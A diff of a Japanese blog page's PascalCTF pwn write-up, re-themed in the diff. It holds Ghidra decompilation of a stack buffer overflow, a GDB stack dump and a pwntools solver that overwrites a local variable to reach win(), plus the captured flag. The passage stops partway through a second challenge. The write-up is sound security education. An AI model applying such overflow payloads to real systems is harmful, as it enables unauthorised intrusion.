@@ -1,126 +1,150 @@
+
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ja" data-theme="dark">
 
 <head>
-    <title>Figaro&#x27;s Blog</title>
+    <meta charset="UTF-8"><meta http-equiv="Content-Security-Policy"
+content="default-src 'self';font-src 'self' data:;img-src 'self' https://* data:;media-src 'self';style-src 'self';frame-src player.vimeo.com https://www.youtube-nocookie.com;connect-src 'self';script-src 'self'">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="base" content="https://figaro-san.github.io">
+
     
-    <meta http-equiv="content-type" content="text/html; charset=utf-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-    <meta name="robots" content="noodp"/>
+    <title>Figaro&#39;s Blog • PascalCTF Writeup</title>
+
+    
+    
+        <link rel="icon" href="https://figaro-san.github.io/butterfly.jpg"/>
+    
+    
+
+    
+    
+
+    
+    
+    
+        
+            <link rel="stylesheet" href="https://figaro-san.github.io/custom_subset.css?h=0b9535a28bc3d5bf2321">
+        
+    
+
+    
+        <link rel="stylesheet" href="https://figaro-san.github.io/giallo.css?h=9293c4e140e8ce94448f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/main.css?h=bb64d60212f7ef93597f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/skins/lavender.css?h=31ee0a710ed660d122f6" />
+
+    <meta name="color-scheme" content="dark" />
+        <meta name="description" content="" />
+        <meta property="og:description" content="" />
+
+    
+
+    <meta property="og:title" content="PascalCTF Writeup" />
+    <meta property="og:type" content="article" />
+
+    
+<meta property="og:locale" content="ja_JP" />
+
+    <meta property="og:url" content="https://figaro-san.github.io/pascalctf/" /><meta property="og:site_name" content="Figaro&#39;s Blog">
     <meta name="google-site-verification" content="g4e1f-rfOGwL8eft4txNmLdl2trU4nFIKvIdVoXx6V8" />
 
-    <link rel="stylesheet" href="https://figaro-san.github.io/style.css">
-    <link rel="stylesheet" href="https://figaro-san.github.io/color/green.css">
+</head>
 
-        <link rel="stylesheet" href="https://figaro-san.github.io/color/background_dark.css">
-    
-    <link rel="stylesheet" href="https://figaro-san.github.io/font-hack-subset.css">
 
-    <meta name="description" content="">
-
-    <meta property="og:description" content="">
-    <meta property="og:title" content="Figaro's Blog">
-    <meta property="og:type" content="article">
-    <meta property="og:url" content="https://figaro-san.github.io/pascalctf/">
-
-    <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:description" content="">
-    <meta name="twitter:title" content="Figaro's Blog">
-    <meta property="twitter:domain" content="figaro-san.github.io">
-    <meta property="twitter:url" content="https://figaro-san.github.io/pascalctf/">
-
-        <link rel="shortcut icon" type="image&#x2F;x-icon" href="/butterfly.jpg">
-    
-    </head>
-
-<body class="">
-<div class="container">
-    
-    <header class="header">
-        <div class="header__inner">
-            <div class="header__logo">
-                    
-                <a href="https://figaro-san.github.io" style="text-decoration: none;">
-                    <div class="logo">
-                      
-                            Figaro&#x27;s Blog
-                        
-                    </div>
-                </a>
-            </div>
+<body dir="ltr">
+    <a href="#main-content" id="skip-link">コンテンツにスキップ</a>
+    <header>
+    <nav class="navbar">
+        <div class="nav-title">
+            <a class="home-title" href="https://figaro-san.github.io/">Figaro&#39;s Blog</a>
         </div>
+            <div class="nav-navs">
+                <ul>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/tags/">tags
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/whoami/">whoami
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/about/">about
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/links/">links
+                                </a>
+                            </li>
+                        <li class="menu-icons-container">
+                        <ul class="menu-icons-group">
+                            
+
+                            
+                            
+
+                            </ul>
+                    </li>
+                </ul>
+            </div>
+        
+    </nav>
+</header>
+
+    <div class="content" id="main-content">
 
         
         
-                <nav class="menu">
-            <ul class="menu__inner">
-                <li class="active"><a href="https://figaro-san.github.io">blog</a></li>
-            
-                <li><a href="https://figaro-san.github.io/tags">tags</a></li>
-            
-                <li><a href="https://figaro-san.github.io/whoami">whoami</a></li>
-            
-                <li><a href="https://figaro-san.github.io/about">about</a></li>
-            
-                <li><a href="https://figaro-san.github.io/links">links</a></li>
-            </ul>
-        </nav>
-    
-    
-        
-    </header>
-    
 
-    <div class="content">
-        
-    <div class="post">
-        
-    <h1 class="post-title"><a href="https://figaro-san.github.io/pascalctf/">PascalCTF Writeup</a></h1>
-    <div class="post-meta-inline">
-        
-    <span class="post-date">
-            2025-03-21
-        </span>
 
-    </div>
 
-    
-        <span class="post-tags-inline">
-                :: tags:&nbsp;
-                <a class="post-tag" href="https://figaro-san.github.io/tags/ctf/">#CTF</a></span>
-    
 
-        <div class="post-content">
-            <h1 id="korehahe">これは何</h1>
+
+<main>
+    <article class="h-entry">
+        <h1 class="p-name article-title">
+            PascalCTF Writeup
+        </h1>
+        <data class="u-url u-uid" value="https://figaro-san.github.io/pascalctf/"></data>
+
+        <ul class="meta"><span class="hidden p-author h-card">
+<a rel="author" href="https://figaro-san.github.io" class="u-url " title=""></a>
+</span>
+<li><time class="dt-published" datetime="2025-03-21">21 3月 2025</time></li><li title="1042 文字"><span class='separator' aria-hidden='true'>•</span>2 分の読了時間</li><li class="tag"><span class='separator' aria-hidden='true'>•</span>Tags:&nbsp;</li><li class="tag"><a class="p-category" href="https://figaro-san.github.io/tags/ctf/">CTF</a></li>
+        </ul><section class="e-content body"><h1 id="korehahe">これは何</h1>
 <p>PascalCTFのwriteupです。例のごとく私はpwnしか解答していません。なんなら開催時間が5時間かつ寝たので3問中1問しか回答できませんでしたが、pwn全問の解答を掲載します。</p>
 <h1 id="morris-worm">Morris Worm</h1>
 <p>接続先とバイナリが配布されます。以下はGhidraの解析結果です。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span>undefined8 </span><span style="color: #7AA2F7;">main</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">void</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span>undefined8 </span><span class="z-13">main</span><span class="z-18">(</span><span class="z-24">void</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  EVP_PKEY_CTX </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">ctx</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  char</span><span style="color: #9ABDF5;"> local_38 [</span><span style="color: #FF9E64;">44</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  int</span><span style="color: #9ABDF5;"> local_c</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  </span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  signal</span><span style="color: #9ABDF5;">(</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">e</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">handle_alarm</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  ctx </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (EVP_PKEY_CTX </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  alarm</span><span style="color: #9ABDF5;">(</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  init</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">ctx</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  local_c </span><span style="color: #89DDFF;">=</span><span style="color: #F7768E;"> 0x</span><span style="color: #FF9E64;">45</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Do you want to say something?</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">local_38</span><span style="color: #89DDFF;">,</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">539</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">stdin</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> (local_c </span><span style="color: #BB9AF7;">==</span><span style="color: #F7768E;"> 0x</span><span style="color: #FF9E64;">539</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Welcome back Kevin !</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    win</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Bye</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  return</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-18">  EVP_PKEY_CTX </span><span class="z-15">*</span><span class="z-18">ctx</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  char</span><span class="z-18"> local_38 [</span><span class="z-33">44</span><span class="z-18">]</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  int</span><span class="z-18"> local_c</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  </span></span>
+<span class="giallo-l"><span class="z-13">  signal</span><span class="z-18">(</span><span class="z-30">0x</span><span class="z-33">e</span><span class="z-15">,</span><span class="z-13">handle_alarm</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  ctx </span><span class="z-15">=</span><span class="z-18"> (EVP_PKEY_CTX </span><span class="z-15">*</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  alarm</span><span class="z-18">(</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  init</span><span class="z-18">(</span><span class="z-13">ctx</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  local_c </span><span class="z-15">=</span><span class="z-30"> 0x</span><span class="z-33">45</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Do you want to say something?</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  fgets</span><span class="z-18">(</span><span class="z-13">local_38</span><span class="z-15">,</span><span class="z-30">0x</span><span class="z-33">539</span><span class="z-15">,</span><span class="z-13">stdin</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> (local_c </span><span class="z-24">==</span><span class="z-30"> 0x</span><span class="z-33">539</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">    puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Welcome back Kevin !</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">    win</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-13">    puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Bye</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  return</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>典型的なBOFで、local_cを0x539に上書きするような問題になっていると分かります。</p>
 <p>また、下記はGBDでスタックを覗いた時の結果です。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>0x7fffffffe140: 0x0000000000000a41      0x0000000000000000</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>0x7fffffffe140: 0x0000000000000a41      0x0000000000000000</span></span>
 <span class="giallo-l"><span>0x7fffffffe150: 0x0000000000000000      0x00007ffff7fe49f0</span></span>
 <span class="giallo-l"><span>                                                +--- これ0x539に書き換えたい</span></span>
 <span class="giallo-l"><span>                                                |</span></span>
@@ -128,61 +152,61 @@
 <span class="giallo-l"><span>0x7fffffffe170: 0x00007fffffffe210      0x00007ffff7dbb488</span></span></code></pre>
 <p>0x0a41は僕の入力「A\n」です。また0x45がある位置がlocal_cの領域であると分かります。</p>
 <p>よって、44byteの入力バッファの先に上書きしたいlocal_cの値があると分かりました。これを元にsolverを書きます。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./worm</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">file</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = process(file)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">morrisworm.challs.pascalctf.it</span><span style="color: #89DDFF;">&quot;,</span><span style="color: #FF9E64;"> 1337</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
+<span class="giallo-l"><span class="z-25">file</span><span class="z-15"> = &#39;</span><span class="z-20">./worm</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">file</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = process(file)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">morrisworm.challs.pascalctf.it</span><span class="z-15">&quot;,</span><span class="z-33"> 1337</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">44</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> +=</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;\x39\x05\x00\x00&#39;</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">44</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> +=</span><span class="z-24"> b</span><span class="z-15">&#39;\x39\x05\x00\x00&#39;</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre>
 <p>フラグ: <code>pascalCTF{y0u_F0uNd-Th3_n3w_mi113n1um-bug???}</code></p>
 <h1 id="unpwnable-shop">Unpwnable_shop</h1>
 <p>接続先とバイナリが貰えるので、またGhidraで解析します(変な変数は私がそう命名しただけ)</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span>undefined8 </span><span style="color: #7AA2F7;">main</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">void</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span>undefined8 </span><span class="z-13">main</span><span class="z-18">(</span><span class="z-24">void</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  EVP_PKEY_CTX </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">ctx</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  int</span><span style="color: #9ABDF5;"> menu_select</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  char</span><span style="color: #C0CAF5;"> name</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">76</span><span style="color: #9ABDF5;">] [</span><span style="color: #FF9E64;">76</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  int</span><span style="color: #9ABDF5;"> input_size</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  </span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  signal</span><span style="color: #9ABDF5;">(</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">e</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">handle_alarm</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  ctx </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (EVP_PKEY_CTX </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  alarm</span><span style="color: #9ABDF5;">(</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  init</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">ctx</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  input_size </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 81</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Welcome to Unpwnable shop!</span><span style="color: #89DDFF;">\n</span><span style="color: #9ECE6A;">***Now with support for abnormally long usernames!!1!***</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  puts</span><span style="color: #9ABDF5;">(</span></span>
-<span class="giallo-l"><span style="color: #89DDFF;">      &quot;</span><span style="color: #9ECE6A;">To continue insert your name (don</span><span style="color: #89DDFF;">\&#39;</span><span style="color: #9ECE6A;">t even think about overwriting some return addresses, you ca n</span><span style="color: #89DDFF;">\&#39;</span><span style="color: #9ECE6A;">t lmao) :</span><span style="color: #89DDFF;">&quot;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">      )</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">name</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">76</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">input_size</span><span style="color: #89DDFF;">,</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">FILE </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #7AA2F7;">stdin</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Welcome to the shop </span><span style="color: #C0CAF5;">%s</span><span style="color: #89DDFF;">\n\n\n&quot;,</span><span style="color: #C0CAF5;">name</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">76</span><span style="color: #9ABDF5;">])</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  printMenu</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  scanf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&amp;%</span><span style="color: #7AA2F7;">d</span><span style="color: #89DDFF;">,&amp;</span><span style="color: #7AA2F7;">menu_select</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  getchar</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> (menu_select </span><span style="color: #BB9AF7;">!=</span><span style="color: #FF9E64;"> 0</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">finding stuff to sell...</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    sleep</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    if</span><span style="color: #9ABDF5;"> (menu_select </span><span style="color: #BB9AF7;">==</span><span style="color: #FF9E64;"> 69</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">What was your name again? I forgot it.</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">name</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">76</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">input_size</span><span style="color: #89DDFF;">,</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">FILE </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #7AA2F7;">stdin</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Ok, just hold on while i finish searching.</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      sleep</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">didn</span><span style="color: #89DDFF;">\&#39;</span><span style="color: #9ECE6A;">t find anything :(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Bye!</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  return</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-18">  EVP_PKEY_CTX </span><span class="z-15">*</span><span class="z-18">ctx</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  int</span><span class="z-18"> menu_select</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  char</span><span class="z-25"> name</span><span class="z-18">[</span><span class="z-33">76</span><span class="z-18">] [</span><span class="z-33">76</span><span class="z-18">]</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  int</span><span class="z-18"> input_size</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  </span></span>
+<span class="giallo-l"><span class="z-13">  signal</span><span class="z-18">(</span><span class="z-30">0x</span><span class="z-33">e</span><span class="z-15">,</span><span class="z-13">handle_alarm</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  ctx </span><span class="z-15">=</span><span class="z-18"> (EVP_PKEY_CTX </span><span class="z-15">*</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  alarm</span><span class="z-18">(</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  init</span><span class="z-18">(</span><span class="z-13">ctx</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  input_size </span><span class="z-15">=</span><span class="z-33"> 81</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Welcome to Unpwnable shop!</span><span class="z-15">\n</span><span class="z-20">***Now with support for abnormally long usernames!!1!***</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  puts</span><span class="z-18">(</span></span>
